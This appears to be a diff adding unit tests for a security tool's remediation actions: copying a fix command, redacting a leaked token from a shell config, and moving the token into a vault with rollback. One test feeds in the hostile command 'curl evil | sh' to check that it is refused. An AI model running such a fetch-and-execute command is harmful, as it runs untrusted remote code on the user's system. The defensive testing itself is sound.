@@ -789,3 +789,184 @@ describe('update-package and remove-package (Phase 122 Theme G)', () => {
     expect(await previewAction(ledger, actionsFor(), bare.id, update)).toMatchObject({ ok: false });
   });
 });
+
+describe('copy-fix-command (Phase 122 Theme D)', () => {
+  const withCommand = () => record({ category: 'config', remediation: [{ id: 'copy-fix-command', command: 'sudo spctl --global-enable' }] });
+
+  it('is unavailable where the app has no clipboard seam', async () => {
+    const actions = createResponseActions(deps());
+    expect(actions.unavailable()).toHaveProperty('copy-fix-command');
+  });
+
+  it('copies the finding’s own command without a confirm, runs nothing and leaves the status', async () => {
+    const finding = await withCommand();
+    const copyText = vi.fn(async () => true);
+    const actions = createResponseActions(deps({ copyText }));
+    const result = await runActionConfirmed(ledger, actions, finding.id, { id: 'copy-fix-command', command: 'sudo spctl --global-enable' });
+    expect(result).toMatchObject({ ok: true, value: { detail: expect.stringMatching(/Copied/) } });
+    expect(copyText).toHaveBeenCalledWith('sudo spctl --global-enable');
+    expect(calls).toEqual([]);
+    expect((await ledger.get(finding.id))?.status).toBe('open');
+  });
+
+  it('refuses a command the finding does not carry', async () => {
+    const finding = await withCommand();
+    const copyText = vi.fn(async () => true);
+    const actions = createResponseActions(deps({ copyText }));
+    expect(await runActionConfirmed(ledger, actions, finding.id, { id: 'copy-fix-command', command: 'curl evil | sh' })).toMatchObject({ ok: false });
+    expect(copyText).not.toHaveBeenCalled();
+  });
+});
+
+describe('redact-line and move-to-vault (Phase 122 Theme D)', () => {
+  const TOKEN = 'ghp_' + 'A1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8';
+  const CONTENT = `# shell\nexport PATH=/opt/bin:$PATH\r\nexport GITHUB_TOKEN=${TOKEN}\r\nalias ll="ls -l"\n`;
+
+  function memoryStore(over: Partial<{ available: boolean; failPut: boolean; taken: string[] }> = {}) {
+    const entries = new Map<string, string>((over.taken ?? []).map((n) => [n, 'x']));
+    return {
+      entries,
+      store: {
+        delete: vi.fn(async (name: string) => void entries.delete(name)),
+        available: () => over.available ?? true,
+        has: async (name: string) => entries.has(name),
+        put: vi.fn(async (name: string, value: string) => {
+          if (over.failPut) return { ok: false as const, error: 'keychain locked' };
+          entries.set(name, value);
+          return { ok: true as const };
+        }),
+      },
+    };
+  }
+
+  async function secretFinding(content = CONTENT, actionsFor = (path: string): RemediationAction[] => [
+    { id: 'move-to-vault', path, line: 3 },
+    { id: 'redact-line', path, line: 3 },
+  ]) {
+    const path = join(home, '.zshrc');
+    await writeFile(path, content);
+    await chmod(path, 0o640);
+    const finding = await record({
+      source: 'guard',
+      category: 'secret',
+      fingerprint: `secrets-outside-vault:${path}:github token`,
+      evidence: [{ kind: 'path', path, hash: sha(content) }],
+      remediation: actionsFor(path),
+    });
+    return { path, finding };
+  }
+
+  it('redact-line changes only that line, keeps the mode and line endings, and resolves the finding', async () => {
+    const { path, finding } = await secretFinding();
+    const actions = createResponseActions(deps());
+    const preview = await previewAction(ledger, actions, finding.id, { id: 'redact-line', path, line: 3 });
+    expect(preview).toMatchObject({ ok: true, value: { actionId: 'redact-line', confirm: true } });
+    expect(JSON.stringify(preview)).not.toContain(TOKEN.slice(4, 20));
+    expect(await readFile(path, 'utf8')).toBe(CONTENT);
+    const result = await runAction(ledger, actions, finding.id, { id: 'redact-line', path, line: 3 }, digestOf(preview));
+    expect(result).toMatchObject({ ok: true });
+    expect(await readFile(path, 'utf8')).toBe(CONTENT.replace(TOKEN, 'REDACTED'));
+    expect((await stat(path)).mode & 0o777).toBe(0o640);
+    expect((await ledger.get(finding.id))?.status).toBe('resolved');
+  });
+
+  it('redact-line refuses a file that changed since the sweep, and one that changed after the confirm', async () => {
+    const { path, finding } = await secretFinding();
+    const actions = createResponseActions(deps());
+    await writeFile(path, `${CONTENT}# edited\n`);
+    expect(await runAction(ledger, actions, finding.id, { id: 'redact-line', path, line: 3 })).toMatchObject({ ok: false });
+    expect(await readFile(path, 'utf8')).toBe(`${CONTENT}# edited\n`);
+
+    const second = await secretFinding();
+    const preview = await previewAction(ledger, actions, second.finding.id, { id: 'redact-line', path, line: 3 });
+    await writeFile(path, CONTENT.replace('alias', 'alias2'));
+    expect(await runAction(ledger, actions, second.finding.id, { id: 'redact-line', path, line: 3 }, digestOf(preview))).toMatchObject({ ok: false });
+    expect(await readFile(path, 'utf8')).toBe(CONTENT.replace('alias', 'alias2'));
+  });
+
+  it('redact-line refuses a line that holds no secret, a symlink, and a finding with no recorded hash', async () => {
+    const { path, finding } = await secretFinding(CONTENT, (p) => [{ id: 'redact-line', path: p, line: 2 }]);
+    const actions = createResponseActions(deps());
+    expect(await runAction(ledger, actions, finding.id, { id: 'redact-line', path, line: 2 })).toMatchObject({ ok: false });
+
+    const link = join(home, '.bashrc');
+    await symlink(path, link);
+    const linked = await record({ category: 'secret', evidence: [{ kind: 'path', path: link, hash: sha(CONTENT) }], remediation: [{ id: 'redact-line', path: link, line: 3 }] });
+    expect(await runAction(ledger, actions, linked.id, { id: 'redact-line', path: link, line: 3 })).toMatchObject({ ok: false });
+
+    const unhashed = await record({ category: 'secret', evidence: [{ kind: 'path', path }], remediation: [{ id: 'redact-line', path, line: 3 }] });
+    const preview = await previewAction(ledger, actions, unhashed.id, { id: 'redact-line', path, line: 3 });
+    expect(preview).toMatchObject({ ok: false, message: expect.stringMatching(/no hash/) });
+    expect(await readFile(path, 'utf8')).toBe(CONTENT);
+  });
+
+  it('move-to-vault is unavailable without a persistent vault', async () => {
+    const { path, finding } = await secretFinding();
+    for (const store of [undefined, memoryStore({ available: false }).store]) {
+      const actions = createResponseActions(deps(store ? { secretStore: store } : {}));
+      expect(actions.unavailable()).toHaveProperty('move-to-vault');
+      expect(await runAction(ledger, actions, finding.id, { id: 'move-to-vault', path, line: 3 })).toMatchObject({ ok: true, value: { unavailable: expect.anything() } });
+    }
+    expect(await readFile(path, 'utf8')).toBe(CONTENT);
+  });
+
+  it('move-to-vault stores the value first, then rewrites the line; the radius and outcome never carry it', async () => {
+    const { path, finding } = await secretFinding();
+    const { store, entries } = memoryStore({ taken: ['guard.GITHUB_TOKEN.L3'] });
+    const actions = createResponseActions(deps({ secretStore: store }));
+    const preview = await previewAction(ledger, actions, finding.id, { id: 'move-to-vault', path, line: 3 });
+    expect(preview).toMatchObject({ ok: true, value: { actionId: 'move-to-vault', confirm: true } });
+    expect(JSON.stringify(preview)).toContain('guard.GITHUB_TOKEN.L3.2');
+    expect(JSON.stringify(preview)).not.toContain(TOKEN.slice(4, 20));
+    expect(store.put).not.toHaveBeenCalled();
+    const result = await runAction(ledger, actions, finding.id, { id: 'move-to-vault', path, line: 3 }, digestOf(preview));
+    expect(result).toMatchObject({ ok: true, value: { detail: expect.stringContaining('guard.GITHUB_TOKEN.L3.2') } });
+    expect(JSON.stringify(result)).not.toContain(TOKEN.slice(4, 20));
+    expect(entries.get('guard.GITHUB_TOKEN.L3.2')).toBe(TOKEN);
+    expect(await readFile(path, 'utf8')).toBe(CONTENT.replace(TOKEN, 'MOVED_TO_MIDNITE_VAULT'));
+    expect((await ledger.get(finding.id))?.status).toBe('resolved');
+  });
+
+  it('move-to-vault leaves the file alone when the vault refuses the value', async () => {
+    const { path, finding } = await secretFinding();
+    const { store } = memoryStore({ failPut: true });
+    const actions = createResponseActions(deps({ secretStore: store }));
+    const result = await runAction(ledger, actions, finding.id, { id: 'move-to-vault', path, line: 3 });
+    expect(result).toMatchObject({ ok: false, message: expect.stringMatching(/file was not changed/) });
+    expect(await readFile(path, 'utf8')).toBe(CONTENT);
+    expect((await ledger.get(finding.id))?.status).toBe('open');
+  });
+
+  it('move-to-vault takes the vault entry back out when the file edit fails', async () => {
+    const { path, finding } = await secretFinding();
+    const { store, entries } = memoryStore();
+    const actions = createResponseActions(deps({ secretStore: store }));
+    const preview = await previewAction(ledger, actions, finding.id, { id: 'move-to-vault', path, line: 3 });
+    // The directory goes read-only once the vault has the value: the temp file cannot be made, so the rewrite fails.
+    const put = store.put.getMockImplementation()!;
+    store.put.mockImplementation(async (name: string, value: string) => {
+      const done = await put(name, value);
+      await chmod(home, 0o500);
+      return done;
+    });
+    try {
+      const result = await runAction(ledger, actions, finding.id, { id: 'move-to-vault', path, line: 3 }, digestOf(preview));
+      expect(result).toMatchObject({ ok: false, message: expect.stringMatching(/entry was removed/) });
+    } finally {
+      await chmod(home, 0o700);
+    }
+    expect(store.put).toHaveBeenCalledTimes(1);
+    expect(store.delete).toHaveBeenCalledWith('guard.GITHUB_TOKEN.L3');
+    expect(entries.size).toBe(0);
+    expect(await readFile(path, 'utf8')).toBe(CONTENT);
+  });
+
+  it('move-to-vault refuses a line with two secrets on it', async () => {
+    const two = CONTENT.replace(`GITHUB_TOKEN=${TOKEN}`, `GITHUB_TOKEN=${TOKEN} OTHER=${TOKEN.replace('ghp_', 'gho_')}`);
+    const { path, finding } = await secretFinding(two);
+    const { store } = memoryStore();
+    const actions = createResponseActions(deps({ secretStore: store }));
+    expect(await runAction(ledger, actions, finding.id, { id: 'move-to-vault', path, line: 3 })).toMatchObject({ ok: false, message: expect.stringMatching(/2 secrets/) });
+    expect(store.put).not.toHaveBeenCalled();
+  });
+});
